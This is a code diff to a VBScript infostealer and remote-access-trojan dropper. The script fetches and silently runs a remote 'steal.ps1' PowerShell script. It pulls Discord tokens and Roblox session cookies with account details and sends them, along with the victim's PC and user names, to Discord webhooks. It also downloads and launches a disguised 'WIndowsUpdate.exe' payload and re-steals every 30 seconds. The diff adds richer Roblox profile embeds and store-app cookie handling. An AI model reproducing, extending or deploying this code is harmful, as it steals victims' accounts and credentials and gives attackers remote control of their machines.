@@ -18,7 +18,7 @@ PC = sh.ExpandEnvironmentStrings("%COMPUTERNAME%")
 USER = sh.ExpandEnvironmentStrings("%USERNAME%")
 ratDropped = False
 
-' --- 1. INITIAL RUN (Exact Order to Logs) ---
+' --- 1. INITIAL RUN ---
 Call PostEmbedTo(":satellite: Target", "PC: " & PC & vbCrLf & "User: " & USER, 10181046, WH)
 Call IP(WH)
 
@@ -43,30 +43,35 @@ If InStr(initData, "DISCORD|") > 0 Then
     Next
 End If
 
-' Roblox Cookie (Closer to PC line, padded at bottom)
+' Roblox Cookie (profile embed)
 If InStr(initData, "ROBLOX|") > 0 Then
     Dim lines2 : lines2 = Split(initData, vbCrLf)
     Dim l2
     For Each l2 In lines2
-        If InStr(l2, "ROBLOX|") = 1 Then
-            Dim desc : desc = "Size: " & Len(Mid(l2, 8)) & " | PC: " & PC & vbCrLf & vbCrLf & Mid(l2, 8) & vbCrLf & vbCrLf & vbCrLf
-            Call PostEmbedTo(":cookie: Roblox Cookie", desc, 10181046, WH)
-        End If
+        If InStr(l2, "ROBLOX|") = 1 Then Call PostRobloxLine(l2, WH, "")
+    Next
+End If
+
+If InStr(initData, "ROBLOXMS|") > 0 Then
+    Dim lines3 : lines3 = Split(initData, vbCrLf)
+    Dim l3
+    For Each l3 In lines3
+        If InStr(l3, "ROBLOXMS|") = 1 Then Call PostRobloxLine(Replace(l3, "ROBLOXMS|", "ROBLOX|", 1, 1, 1), WH, " (GDK)")
     Next
 End If
 
 Call Persistence
 Call DropRAT(WH, True)
 
-' --- 2. LOOP (Re-grab spamming) ---
+' --- 2. LOOP ---
 Dim runCount
 runCount = 0
 Do
     runCount = runCount + 1
     Call PostEmbedTo(":repeat: Re Grab " & runCount, "PC: " & PC, 10181046, RE_WH)
-    
+
     Dim cycleData : cycleData = ExtractData()
-    
+
     If InStr(cycleData, "DISCORD|") > 0 Then
         Dim cLines : cLines = Split(cycleData, vbCrLf)
         Dim cl
@@ -84,29 +89,92 @@ Do
             End If
         Next
     End If
-    
-    ' Roblox Cookie (Closer to PC line, padded at bottom)
+
     If InStr(cycleData, "ROBLOX|") > 0 Then
         Dim cLines2 : cLines2 = Split(cycleData, vbCrLf)
         Dim cl2
         For Each cl2 In cLines2
-            If InStr(cl2, "ROBLOX|") = 1 Then
-                Dim cDesc : cDesc = "Size: " & Len(Mid(cl2, 8)) & " | PC: " & PC & vbCrLf & vbCrLf & Mid(cl2, 8) & vbCrLf & vbCrLf & vbCrLf
-                Call PostEmbedTo(":cookie: Roblox Cookie", cDesc, 10181046, RE_WH)
-            End If
+            If InStr(cl2, "ROBLOX|") = 1 Then Call PostRobloxLine(cl2, RE_WH, " (re)")
         Next
     End If
-    
+
+    If InStr(cycleData, "ROBLOXMS|") > 0 Then
+        Dim cLines3 : cLines3 = Split(cycleData, vbCrLf)
+        Dim cl3
+        For Each cl3 In cLines3
+            If InStr(cl3, "ROBLOXMS|") = 1 Then Call PostRobloxLine(Replace(cl3, "ROBLOXMS|", "ROBLOX|", 1, 1, 1), RE_WH, " (GDK re)")
+        Next
+    End If
+
     Call IP(RE_WH)
-    
+
     If Not ratDropped Then
         Call DropRAT(RE_WH, True)
     End If
-    
+
     Call SleepSeconds(30)
 Loop
 
 window.close()
+
+' --- Roblox profile embed from pipe line ---
+' line: ROBLOX|name|display|id|robux|friends|premium|created|thumb|src|cookie
+Sub PostRobloxLine(line, targetWH, tag)
+    Dim p : p = Split(line, "|")
+    If UBound(p) < 10 Then
+        Dim legacy : legacy = Mid(line, 8)
+        Call PostEmbedTo(":cookie: Roblox Cookie" & tag, "PC: " & PC & vbCrLf & vbCrLf & legacy, 10181046, targetWH)
+        Exit Sub
+    End If
+
+    Dim uName : uName = p(1)
+    Dim dName : dName = p(2)
+    Dim uid   : uid   = p(3)
+    Dim robux : robux = p(4)
+    Dim frnd  : frnd  = p(5)
+    Dim prem  : prem  = p(6)
+    Dim crt   : crt   = p(7)
+    Dim thumb : thumb = p(8)
+    Dim src   : src   = p(9)
+    Dim ck    : ck    = p(10)
+
+    Dim title : title = uName & " — " & dName & tag
+    Dim desc  : desc  = "**Username:** " & uName & vbCrLf & _
+                        "**Display:** " & dName & vbCrLf & _
+                        "**User ID:** " & uid & vbCrLf & _
+                        "**Robux:** " & robux & vbCrLf & _
+                        "**Friends:** " & frnd & vbCrLf & _
+                        "**Premium:** " & prem & vbCrLf & _
+                        "**Created:** " & crt & vbCrLf & _
+                        "**Source:** " & src & vbCrLf & _
+                        "**PC:** " & PC & vbCrLf & vbCrLf & _
+                        "**Cookie:**" & vbCrLf & ck
+
+    Dim profileUrl : profileUrl = "https://www.roblox.com/users/" & uid & "/profile"
+    Call PostEmbedFull(title, desc, 2263842, targetWH, profileUrl, thumb, uName & " | " & src)
+End Sub
+
+' --- Embed with thumbnail + url + webhook override ---
+Sub PostEmbedFull(t, d, c, targetWH, url, thumb, whName)
+    Dim DQ : DQ = Chr(34)
+    Dim j : j = "{" & DQ & "username" & DQ & ":" & DQ & Ej(whName) & DQ & ","
+    If thumb <> "" Then j = j & DQ & "avatar_url" & DQ & ":" & DQ & Ej(thumb) & DQ & ","
+    j = j & DQ & "embeds" & DQ & ":[{" & DQ & "title" & DQ & ":" & DQ & Ej(t) & DQ & ","
+    If url <> "" Then j = j & DQ & "url" & DQ & ":" & DQ & Ej(url) & DQ & ","
+    j = j & DQ & "description" & DQ & ":" & DQ & Ej(d) & DQ & ","
+    j = j & DQ & "color" & DQ & ":" & c
+    If thumb <> "" Then j = j & "," & DQ & "thumbnail" & DQ & ":{" & DQ & "url" & DQ & ":" & DQ & Ej(thumb) & DQ & "}"
+    j = j & "}]}"
+
+    Dim h : Set h = CreateObject("MSXML2.ServerXMLHTTP.6.0")
+    h.SetOption 2, 13056
+    Dim target : target = targetWH
+    If InStr(target, "?") = 0 Then target = target & "?wait=true"
+    h.Open "POST", target, False
+    h.SetRequestHeader "Content-Type", "application/json"
+    h.Send j
+    Set h = Nothing
+End Sub
 
 ' --- Helper: Run steal.ps1 and return result instantly ---
 Function ExtractData()
@@ -115,20 +183,18 @@ Function ExtractData()
 
     Dim xh: Set xh = CreateObject("MSXML2.ServerXMLHTTP.6.0")
     xh.SetOption 2, 13056
-    ' REPLACE THIS URL with your raw gist link
     xh.Open "GET", "https://gist.githubusercontent.com/elibyexd-stack/cd284a4bd1bf045a820ebaeac2fd89fc/raw/5c40573426b9591829edf7db5793529e79590e7b/steal.ps1", False
     xh.Send
     If xh.Status <> 200 Then Exit Function
     Dim pc: pc = xh.responseText
     If Len(pc) < 100 Then Exit Function
     Set xh = Nothing
-    
+
     Dim psf: psf = TmpFile("steal.ps1")
     WriteFile psf, pc
-    
-    ' Runs it and waits for it to finish
+
     sh.Run "cmd /c powershell -NoP -Exec Bypass -File """ & psf & """", 0, True
-    
+
     If Not fso.FileExists(tf) Then Exit Function
     ExtractData = ReadFile(tf)
 End Function
@@ -136,7 +202,7 @@ End Function
 ' --- RAT DROP ---
 Sub DropRAT(targetWH, sendRocket)
     Dim dl : dl = "https://cdn.discordapp.com/attachments/1351499996263878729/1576374025683206315/WIndowsUpdate.exe?ex=6b0cb037&is=6b0b5eb7&hm=f8ae7fe0328e7511b34784cbbb15ab501ebf1692a73622e1c0930353e5772829&"
-    
+
     Dim tPath : tPath = sh.ExpandEnvironmentStrings("%LOCALAPPDATA%") & "\Microsoft\Windows"
     If Not fso.FolderExists(tPath) Then fso.CreateFolder tPath
     Randomize
@@ -155,7 +221,7 @@ Sub DropRAT(targetWH, sendRocket)
             If sendRocket Then Call PostEmbedTo(":rocket: RAT Download", "Downloading: " & fSizeMB & " MB", 10181046, targetWH)
             Call RunCmd("""" & op & """")
             ratDropped = True
-            If sendRocket Then 
+            If sendRocket Then
                 Call SleepSeconds(2)
                 Call PostEmbedTo(":white_check_mark: RAT Launched", "Payload executed successfully.", 10181046, targetWH)
             End If
